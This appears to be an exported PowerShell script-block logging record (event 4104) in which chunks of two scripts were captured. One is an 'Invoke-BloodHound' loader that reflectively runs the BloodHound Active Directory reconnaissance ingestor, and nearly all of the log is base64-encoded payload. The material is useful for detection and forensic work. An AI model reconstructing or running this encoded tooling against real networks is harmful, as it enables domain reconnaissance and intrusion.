+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (41 of 68): CrZ9cXagcMUm/s/uq7U1sgZaYeSp/g1/jhCFGb/at5kChmNrS0xxAKeUaWF+QBmA0f/121f0oB9b0zWDIUpvPBq/uSlsRkMx3Bvdfl
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (42 of 68): RlhRvuniZutK8//ZmTnxcKHKrJEobhs+GJVp8WWsQFugjvP+XwUXBMspiPN144P1TtgNucDJUR1acnsLeKyx9Bfrwytng+GldG4go4
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (43 of 68): nyV7GFx1FS/2TCemKVe4dRfEOsFus9iJory0vePypsGoPwkQbijaC38Ne/e/3leYTEKYEqvuNP46ZYvtmsFXaO0ZTBzPXio8hFPyNv
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (44 of 68): t0xWGp+1ILcUbYBCHVnCLu2BV5aGeIN0aPcI87I2RXkPdu+4ghBDWL7UeqhV+ypUFnq6DH4KZ+3ui3RYEjYgVH2Ml66lDDx6c4XXOh
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (45 of 68): jwbxr69n+s/F90LVzv/M9+CNYdh8HDSIkz8NRX4jrCuJvCuNPgK+8O3JssIu21QSx7Jl31Jah7mi2/YKdro+buT17sqRU8zvjtrrxg
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (46 of 68): 3fb2N008//b3t5PDcczb2fwFVvReMwzJuVYM6rVun9P9rT7+9nh7d7uwqGT+1sT3WW6jZh5XtwB1jm3Yy7J5JvQMya+nIfwzLklqGt
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (47 of 68): uW6OV4LJV1ew9rAgTgpk39k5T1c0Z3nqC3XxxhvsSfPyABXXA33VDTggIPUe4dF13foz/5VE/zuX0f0VoctrZajF22ttr2Si7fUng/
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (48 of 68): jdew9vKu8pSjOnZt2/NlMpeFzsyF1xaZiE5izetxoE2/dQPzVhpq3KBdysnxmKlkbpWzgW/8kny17TqOMXJmUY0pISv02nIcIqRGxl
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (49 of 68): 4AbkBdf8Zcp6qOqb1z6tM2wJgd97RrR+0lbZqztu/PUCNwn+Cg6lKogx/56p8/ugqYOKHCXKtfp0pd8QZDrHLYf13qIW1jV91jVe89
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (50 of 68): GlssqjQs3LjFxgqyNLYqCyopFvKZXq8tvTHDcFJ2wqF/xeltVtJ17LjYqVEdGtUxDH7LLdSHbDsGf6fbtkv4skF/+MRsmnw9hcdNy4
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (51 of 68): pvKsTRyfEf3dysRbsnVCDJNNnz+80eNbipjbOF1VVNqOxvauNEswbke28uYmqniQ2LwkM3sxbtChn/fReAWuz7fY2kdgUe+rssDLWz
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (52 of 68): HFyxPC7FOEIelgVy4f1/4phnphBSV5E4xU1RRNJkrvQDH5rcdIXyQCtR3qp+oR0mhRrRSDVS2QZpKkoVo1F+vh0leUFvGSg+CODUEQ
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (53 of 68): zPEeJgPcmtHA0eSDg8q4gwAJRxQO4nzwc0cWBIADdJwBfyU0R0GBtm8gVYYAOAHg5oDhQd3kpnBHqF071hKMLJ4QvgsckWB6wPb6D/
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (54 of 68): O8X1K7W6R954POFtwbpM/Q9j9fy2BWnVHT6i78gWvWpszrGfZF7krCf88MZZd8WuDwm6Y9es6vowYlrC2TlMMf4tXHyvsMW35J+NG/
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (55 of 68): kF7qN2ydae99tfgE5CMDkHcu1Jkl4kVTPCgwRifp12aruKiO9OC/kusLnaJV+IZqxSutKls9tXuF/wEurWunHWTkCtWCVZaTZZPVhy
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (56 of 68): VgM+LbS4cpxnTXLVtr+jnP+AuULuFzpkDDZ4UbU/KDK0LxV8XbSEtE4DIfpMhd2edtkImZvmcF/Rrd6IqqwZ6FcUPSv54GRTBPElTo
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (57 of 68): N3F2iAb1IjT87rYKDN5LtMAh1cE/d9rIqGIXcu3eP/qU2GG092XJz2IL3719B4DAg1cJnUJPU5tg+PFTaYwawXNJ1PvcsMM4Yv3wE0
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (58 of 68): 3dmVywR2/bGfQoQjZ91r6bzTgOyVlEB28Ge5sARLySOW9bBHMOljifeCTr5VtPazNuJt7A2uGyS47pD2Bu8dF4OKKwcJdDtXWXNFRm
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (59 of 68): 7rrvskaY5vQ1fxXhYKXTnv4IlQz/9Epg4hUd3H5bz7Y2Y/8eSPScBU0GlElCDbdiOpD0eIlae5GZzZ0vwEhF9x8YkK/ydG85MU/v88
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (60 of 68): kR3xxHbze6wgUKKJHPXzxvTbyh769UmJXZ+I9EcSbbEt8Z0KOwl0rN9aDjXFE0Nx9U0mUaeJqm/eE8oYWxVqGBgI8W9vJkMJ9etqVQ
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (61 of 68): Lwt9Ja+1lAJ8h2UkAOF/9B0f6H320KN2XXc9QX3LXx0bb4u4e/2/9gf4gfSdEwFH9QzshUYJ7EroyatQ229wBgF5v22Xuo4Rcf9tnz
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (62 of 68): uSdmxhhHRCw+DY8ldX0wZmZPNjiC+pHFmG1lKsbDmDpt6kttunavmAnvirjvhFhziLdUBFvKweyKM94bdEfUZjdQeUb8ePeOySfQ97
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (63 of 68): yuWFpMcEYPDIy8ZacXhx2SWZTgvTLpDkuWlpH1cOLej82j0tfKWhJzHrnciEZ4o/1r4yy7XPXV5yhHGozFmFm8QmPpZfMGaPzud9Cd
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (64 of 68): 28A497Fez1QrGRqhH5kWvBWc1YYa8qNtpwtr+zyu/J3t+VmGFQgeYPwOzuzNQd76DGzt39WZko9q4Nmlnacz+Pd15j1bky6DTuhbkz
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (65 of 68): 4BVEghW9kq7Iv/C8M5RKKkQoqJMsMFRINhKdFmuJR0YFhGjBiuISYMy0k3hptIL4bbiBXDncSeYQVxYbifeDCsJL5K2uQsWS5VJo8R
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (66 of 68): opQYNDqFK54pOpArzaslY7TSIzdLKlciwVhKHaUVqxCmQ1vNxM8Xx6rRomtg5bJKHZjKlEhwLGzColYnkEXR2NtDb/E8i0lYlr4kTP
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (67 of 68): VnPnYwceIdR7/0wJ+87uPvFTUfvu/07ds6Vx+taX068O33/8G7v1/z3qOhV9V/ac2BGl/2Y1Pmc5tuqPnLVzT+6q/2feO2mrteXbH8
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (68 of 68): NYif3w1W7NCap6oYnhYlwvvL0jGkeJF+RBE7isY4d3PIVyK/32CRME15ET9NEfvG0uBvC/MmD0eUUFgRO34meA8c/djHNB+S8KKSZj
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (1 of 84): function Invoke-BloodHound{     <#     .SYNOPSIS          Runs the BloodHound C# Ingestor using reflect
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (2 of 84): WdMe1eS/mdoX/1tDf7Wt36nVHoy9NOrRwNyXRu1/7PJy20kl65jSshPajlx24onWyrYjjm4rrTqxbfmJbbvus7DtBOuoo7tqauKjFY1
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (3 of 84): lwtDp5xEuK1Vf4Nc+WOtERqv6E+8EFIPtTDr+KR1vu/qgeZRO/qcn9UW/w09wPb/xKk7YxkSPbGD5pG4+TNjYAc/+Aa2PT+AHnp5jeb
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (4 of 84): RvTnUT/IXAjlIyLIDtEgKnjybdOLf1r9uWxo8Ki+irfXS09hhIyXld6GJWxUdjLFzkFReTNgX0RewGQLGaMMvTzP2Z5V5KYaoNkFp7y
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (5 of 84): /c28rLyC9gOIHarAstB45uwBcwfFBy/A/t8a/YV/xX2NNgo2SPZvyC0izaM7g/yEHckJq3quF/RdxlC+QAaqhkgxawzpBSQNqfBaT8r
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (6 of 84): AxU/lof42olt5XjmoL37ptPDuyJIoy59ZY1QNtOB2yXL90lujIooOVPyjLDleMlNfxntJc8mihX85HrU8+47diq/nohl3bUhwif7PK+
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (7 of 84): NUm4I7od3clPcToLdr2GYDA4j3M8xiaPc2qGrYN0wXkLa3UZ3APW4HkB4ZtYwfaHOBS4TqBzSrl2S5W5FJlSSHpBT7HD20AiUoSc2rK
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (8 of 84): pL4EflSaUzkRXDVEKCjdmNI0KAKgcQV7ixGUyKhS+Yq42iYy8BXhBTmMDLvCvck3U3+J+3ZEzqUd0LwGtdK/yKahLI94Vy6CeXaDFtd
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (9 of 84): LiPzAYHu+m81q1GJSKBNgymG0wOVcoCAqrlUltwnh3xwkX5/6rWwI6hw9r+P3hLFn7+71AYeD0tewsMIiMOZ/b5rVXicEPAd8xpkFiy
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (10 of 84): 7rlFzKps4XYrubZkYcKaXtBBXNaOXtBVHG0wdwhIKb6L4C7HsFDwd+loxUTG32ggEjV0ct7ofGF/M2IqihZyDdH6F+L7rlTJOqpxtH
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (11 of 84): Uo/9Q1jcPa/68v+mfMwmMaSPNcaWMk8AbfPhGsw0tcZLpKCKq25ztOcGS9WjkM7dP6uT1/b+jWZ1qtsonvqG64yFK+Rfc+5CLzLrSv
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (12 of 84): LVcPyPRWPzwpvSsQyXowOxQsHVIDKXIXps/gzGTM2CusZN9KLn9ZXrEBFyopTymBmJ8yricOBGe0LWYtjic8Obcfo/cVAVZau6/Xt/
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (13 of 84): wlmr7BpXnlipiiYLtR90/Igy9/4AJ8Ho6BqjlP43QxdheATNmfs7lrq5yOxKmkpa6lS+eSBwKZSl7Fs24VoY9FNo92zLwrw53bsNCj
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (14 of 84): fOTbzGV+PBDqCQ2GGAA4GDBXLVTzqGbIU7pG84wD4CaYN6rbmun8i6777sOxHSiA5he7qPpzBPxlNhrrGK5xDUj8QaPR3oCjY1IbJS
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (15 of 84): 82vNAQvZ/EaC65/3AG/eb3YrrtOjacOPdm9CZgdzrzdM9vwwDquqvLphD0y+c7DxwruIfzmRIQ804mPd9tu5PwR8BzawW34BEu7YtN
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (16 of 84): G3GCTSMr8ZplVm1Klz4ZxA4ZCF36/Kt/kf9YDEMIGoQhbFdAOaYC5bwHKLAbMPINANoGo0avOFxpk21rMY189cVl822t+qH78BL12q
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (17 of 84): QAFl08JVLZM7v91Aohf29omdjeddxmFuYWTOlh5OMw427yN3whYfRx6Gcpip0v6qC7u+iu7YN1qGUQwp5OdqkuqzpR2aiE0Q1lgfVe
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (18 of 84): H/TiidmGQq2SG5w/X1Wc4p35a8hB9byStz2kIFc7AGLSOPPcr2hy8xa0X48MyI78Z1/HjCU50iNruIX2Lude/HS+3Im7EFiGlENVMT
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (19 of 84): g6If6b8HZdaDzaikLt4aZ0xwPyjIgZN1qkHZLY8/es6giruMPqmjXDgqQxi/UEPDskKMwCUlDcqx+l2QCAKuP122Yxxi0oEtn/Wwna
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (20 of 84): iMNH1Cy2XcG9KEN85gWXSCR+6hfczCGZr8e9IazYglrHwnK+2YHjjWekhI2RzIN8RssXEoXhkiqWLSkKLZFlZWhd2Z3rWv5Q+rfnFJ
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (21 of 84): BSEXXsBdsiqf7d24IXp0gyyiAq86CVmjEAlnjmTHcajS4RjLZKfWHHpbwEV5Y2NPjmCBerur9VmlhkF2cOgFXUzI0CD6l6rW9BAuva
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (22 of 84): 2K6NRwBZOOLyTd1wsKuWq67M9NICE+XQEQfwefkJ+HsHeL4jOs/X/07QN5e0tB6fr8fz8GvlXmzf5btwHgq+itLha7R4L9a7zf56zh
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (23 of 84): /z/bL3zD3nnnvvuf3czscgyumH8FF2jPulkUbTsxcTDhfgeQAvI3oxih0ZX9w2QtoTMVSSRoVVj+TPCGnbMMCJTgqMV/j6Clm1D7Ga
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (24 of 84): yd62WiM5u60qkGxvs5iaXNQWZX56Y7ZNl1NfwzKmJdNtVXpyRptlJHNtLJAc0xYGzqVteH9nrjmSulml6x24jHJqJ9bfX2BayfHUta
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (25 of 84): rJbn/LxdNek471ZQi7k/w81tcmo5y3z0TsYt98cre5BrEB30LirJuF2DW+pYS93t60KCft8q0j7GezmhZBvvvOJWw92X3X10/YVUej
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (26 of 84): 4U6uxeRjvu1qEE17wK156NzVYNndmWw0SzUIh7vPEP8GiNT4LCJ5XDec6lIvZw52WcZ+S8c4IudIIoqD+PMkcfMXPa1YLT5HnOKY6Z
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (27 of 84): n3iZgjl5GYtCVfp5M/gHQnMr9zLhLIFWIeI6AjTsIP9JEb0BFU7Ou0uOvb8A8e0GEULemdiRns6lNd0Tk1Cgclo+rvdJz7QMExT+A5
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (28 of 84): d2mI9kbToVhuRiSqbCpbgupBqqN82F1YLJvoKih/Xmgh1zPhiKeG2f4Om47lr63Hfk72jB1tWhBWRkgtmAZ0X4/LaaBKzYvWcYEH0O
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (29 of 84): fDXNLNPXpq7TdZBo2X9LseIf0ycniXKb1udN5sESdhpmVZrUPuTcncFORqpDdtepU3yNlTEX4y21FJT9B2pdys3M4cqinzLIon602O
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (30 of 84): iYuv4gx/OylJr/tE8pIH0f9rIxn/cdtaY8tVR/Z0POC2qpRI92uYNAo4/fC3/TRgf3jeYq+6Y83fnLhp3cR6B47+gcHAndKiA58h+w
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (31 of 84): 0hnKl33zqINY/zBdNgJhrk7e+8XNFP590cyBkDqj5GQQnBJlTexaxZgiY8/MuJfN/swe8/12kSjvvhwrPxRmoZUj95gJcYN/FHyHfw
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (32 of 84): gtyistwIlFZV1qcsqw/jaBTEL7hwhUs7qbwUWeLWKujc6KPZVyuwo+OcV13MZphSgo5RJDtYlakowyZiUBxNuWMX4t5ZBopZyPZn3X
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (33 of 84): Ohe1fIexmICzlsy060flqZNtJ9Z4XPgOfWcxmsvDMiyJN4p6yIydUysKYIux5n3rlfPlBV9kDyzsfJ3BK7818MOQMib/IGSSvQLLnc
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (34 of 84): tYWKM7ilxfnc0uIivgkLQry4zm+yOT2J5XcJ8pWSFzls5J3j2/HYbrfrlIClV32rBLhC19bA4z0M+P+MrgLlHKiKyC06Iy9/1Ht5e3
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (35 of 84): DehOJnMSDLorCbUeYXbpp+sZVfocXh/SNMciwkKHKvijdtGhwgq2qxmB7RHyK9lrICyFHZDI7Ur//fP9uLJ0LneCIUzsumvUGj82hV
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (36 of 84): aubmhrsw4c46Ib5R32FuuBsRu2gEvlF/Y264BxHzNALfqEsxh+9FVgi7Vzcgc/h+zf4+hG1m9gjk1j8XGjzudrQc3OpIdpJ7gdfOwm
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (37 of 84): H+5gRTz+1klorIlG+fmXRCAQwzy3mA7TIXj7c7x1n0xYvrtSwXmpWq+Uwd1Vykkz2oVXO11ztfE6hWTRnhi+sQvkQT/rYmfK1H+Loa
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (38 of 84): KIqCgAUR9+K+/twRFTD9n+85M/fdl6Ti7/f///tp3p05M3PmzH7mzJkzXLsFuVNiJo6n7+dwSbzqcpIOAy10QNRChmqdLtU6NB+F84
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (39 of 84): TLwluwljveLuqqeSoee/NZSz3B8HmzYueyTnk/3652uTsrGTd/XdV18tTLy60I8JK87QEPUzpaipxrFFnLOPC+4PORjKOzhQ3ppJzu
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (40 of 84): 0OLXYR9SuqR28ZHR8Q5rovFhHq3AjpypnahlAWYwAtxW8zDCs3n1d/IwQkjwaRiPspvjpBtDDSHBXbI/SSb+RY19APZGHe2i25pyob
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (41 of 84): ZugWf90ZWfHyfZSPpeJVlHr1wj+1qLWtlUgIOg+Qw7EuFGG9iJuB32ckp9T+Kp8Q0+F1jJwD0qTn95zDpsqfQI7LxlYdYRRULIigQv
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (42 of 84): WIYxs1lB5hGkR97daD59DKf9spsK/2Dh8kTxp324scFV4k97ssRkH+XfoO/reZ8deRH1cLGhRcm4chr/AmjWSmtTMXZm5Wwq+qMBk2
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (43 of 84): pGt9w4s92mpvu/5HgA3VlEz5eYtnIN9EwVqtohVLVbMuuWzCQvRVuHG8w3ou2S/ZefMKoUzWZH7c9xEYSO5YyeOXW91uS4L32ZnmZv
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (44 of 84): VTnKYKWucpCxCtOayr7GKkxkKrsZqzDxqGxvrMK0pLLYlHj9psQrmRJvC1PiEWM4HomODxVjEG/hJcMyhmWvFZK8nTYY0wvGJPXyHD
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (45 of 84): +muqnvFKMJ5S80NhBGG/kjxT+V1weNVGmCzeN8vr8d5+uesuR8nbTW32Nik6o8bi2EQalVe5+l7AdoAKXTOkjMYCStfQR23gtZg5BM
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (46 of 84): jj1J8TzCnrR4OEohI5472HOweG6AxxH3lSKTg9pQdfEs18Up3rB3KhzJjqRbDzRhqYvk0M1BXSR1t4y6uJCHPwR0JvXVN3NdXB2pi6
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (47 of 84): 9EWfNJ1saG3BvzHPu1Y/aET4IwRppA09sYI8GWKH9T9r/oVbQGyMKHhjI7LrSAP/HV0u4Gqbk6bTyf3ECZkAVvxIjNm8wbVAPNoNnx
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (48 of 84): oFFv7JEtCt17QxrwiHnM5PcYku+Jmfw+O+YNVGOImdMm3XyDgnDz7bTgBL05tZrBWy2bJErycuLm22FanD7N2wB+82qVeA/zmDPG79
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (49 of 84): BEbQ1+dCPZ1eOO5ESc5/c8m+moKSD5iTejrxwa8rLydyDBp3oB2t1RnLAIhmU56u2wInV2g/JSWDDPb4T9Ihku/9PoqbS+19IQ42tB
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (50 of 84): CxnuorYyUbsLP6Psxc7fbcXBkvLxQQkHEn7pZkOypGiaM4Od3d2Ge7voIXrng2AchjPVnQkXXJ8YUkoFEXIVociwQvBG2ucNUfEhFh
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (51 of 84): LHuL+9C19l2GDC5B0FK5FNZrZCILbRxInhWVWi0opprCJzq9PuVlMvZROv0DnzHTt454NgKYvHyrC4zdv2dKXxmUlELdxfM/dxyNnN
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (52 of 84): FAIsMeG1VqAkpjlhuALyOOw31hjdF8Kiq+flANOftrqwu8aQ2oWjvsb5/idy0L98W+ukH4kRsl+photfVOY2qxtYMihfD9OdjoQa3f
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (53 of 84): HYWP4lEHjJnaSYn2j0KqvzPvMXX2KPVKq9DjYiAbqhhyPGhCkRq8GdP5ZIERGruZ3Tua0hGnpR5cmNyluhCkWHuzkyqN2ADiNfWmEU
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (54 of 84): 0VXovs2ncYRtG4L/AVL3UXDS1XUKSSzpEnWu6PIs9wEqtwh4ctL2/iFyFeJHPKkL0MOUNiaUB6X+DNAVrypiXmMeQnpSOPaCDAPAvr
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (55 of 84): b/1c5jYDdtpgX77ZM/LeEZQ69JeW+375DYoz7Pgy+E34+Bf9woo71YujmruGQ10ULjCqh9rBcS9zLFFoFJK91rwe+zm8xZEEF123sL
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (56 of 84): NLF99ID8nNuWomr/0SpXuvlbf6u3/sRzptfkbOe25UcKFxL9GHcJK9sKuVmyxxWYDAezIW8itqxE6kIHbfLnTjdaTxLXfqCj3j++dY
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (57 of 84): ka3kq3JmDCZ2Dsb9DTjwZljRZWKMLjvT8rJRwvPgyvCECOrqs383b3PqlU81fg/9H3xVXhzLvY3BlhUTKZ0Z+Lb546hwQgihsizzpp
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (58 of 84): 9Jy9Z7DhNK6uvhv2WEWurgTGcHvH6CFmiS6qrv4b/tharqEdbEZ9DDSHd+ItTDTH93Bj1NhRruLtZ9hhFXxCfG6u4lHGQRf8VqeKdJ
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (59 of 84): hDf6SPv1KMBhu7DvRjdQPcz86xYAyUHb7waAUnfNUw2BhMqI9OvZ8xhHF0g6Xc1dxbKyXd3J9sw7dBfkv+4gQux2IVOIVL3EKzvPUc
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (60 of 84): L+Mk7xMKtrsZ7znotJduMRigPqdQbkO8geDw5aSbS1B05nxNphOWUpweEWVIzpXxG6JtlqKTzqVEbi1n/avpoH2p1ER4OFFZlg8Vif
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (61 of 84): rWnpkcXeat9++Rpd7TkN4yH0hKrXwpEHCirt4XSpoTuTHvcWS7aVI7JUhwcIrFdSS8v9+3gDQPOBJLKQtbJmYiEghte7YmuRfjyAKP
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (62 of 84): mpemE1gIqGSCAQNgJq4GwEycnY52OkwuMlkzk9WeWXbmtTNPtWAsMLNEey1hZ6929rLT006PnWXtLLNzhXauYGefdvbxap5gz5Xacy
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (63 of 84): fXpGMrOKdGvCWnvn+CZqJxtaMJ37JTamSaumbS+aapB4H0oGnqnhSQ4J6LAtLvMKEiR9GSoaNLyKloaIIg4hUd8YqOeCWIeCUU8aqO
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (64 of 84): mtV7Bgf6x8bH9q4eXlsZWrNurH9ocN3qwb3r9u4d7R9YO7hmcGjv2tV71lTWDq7uXz0yvm50uH9sbM3QwMjA8MjQ0JrVw2ODo+Njw6
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (65 of 84): R8TCuhxp8CNV6tgZoGmGlYzZPi+flyaB2HZ+O9Sr1LPQvcm4XJ5vkImtI2s66oiTZSPr2H4MG4t46BYtZAaPQfirANqS6BBtDMWNDu
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (66 of 84): oX7cZhdr/z3V6yNX3s3c27Tjfd5OX0HviMduBafuyKhxT9eupFt9lA4+EnnG6u7o9n2ZD9bLVhNqI283zfWL6il1X/nq9Yvnd2fq2Q
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (67 of 84): 5pqMsKoBvnFFYbdC2Vb5GEkIKuFUDXaoNuW9l0dziKbsvW4WtWe2Q/NLgcYrdjtRVitTUeqzc/vlI5ahRzKAyobCnMoeSkIN3a38sU
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (68 of 84): 0i29loi2G52QgFCw4ji+EDJbqG/+WPCha2B9NVl5q2J+HvhuCZc9qEQu4jEtwm6eTpqi1TxNaY7Ak+7gTDUv1Gv9DzDAAzVAMUNR8v
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (69 of 84): qeaYthTvqr1A3loHyHFjOoTbTZtlxeBEBSr/jsH0ESlOGaBZvb1dNo9TtpGMagbBma5jmhC1u9M3dQBzshyyqRGTv/ag70J8OujjcN
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (70 of 84): sWJKSSS77qXOv+Myt/8LoN66lLrUO6gzsYOu2i5nwuSYztr17IRSGCDxBK9CuKB+8UUecZqEd84wt56hExgZFiAfpZZpRpMry9bho/
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (71 of 84): XnIGWdMlFJ0x03nHcFIWmEn14cwDknFVlGbzkZkj6mX+iYMr0e5q419U+b1P3dnkV1Sw1RLlT2zns7r1lhTeffMZBRQQtrX7INJpzd
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (72 of 84): 1L2vIBZSrNVmghGPgrAQPzWS+xxYwcLcKNIUkeS6PI5cTe06No5QXuzNlIY+tBxzXMtihExNuYKf8BHLSSJSxrF7/G5nU4ILsmhIik
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (73 of 84): ljXFKCbk4pbU0nYg2006HSQbXLBT1FKJxUDHL7pzu+PRIz8a7DCRuf6dBHEZFbDJn2uaxh1XdsPNonTY+M6RwiozAtp6NSZqw0BWie
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (74 of 84): v9I2cZVFSzETMtZJGGxg+0eu9ZV8tEb5WK1ywLS8NB+52Zc/fukZm9LhzxQ/Lo4pKtP0UDPKdQI6ZLxMxL//o1VgPB4P0mgfiv/NZA
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (75 of 84): mYFhhF6ygLp9PprY35NtSDSdJiI7ygi62rlrRp8PSNz7h+w8e/qKVq5DKuYLGc0y50NNg+hxrPvXJXnSzHgLYVwtkvn1BeaR9MU8h2
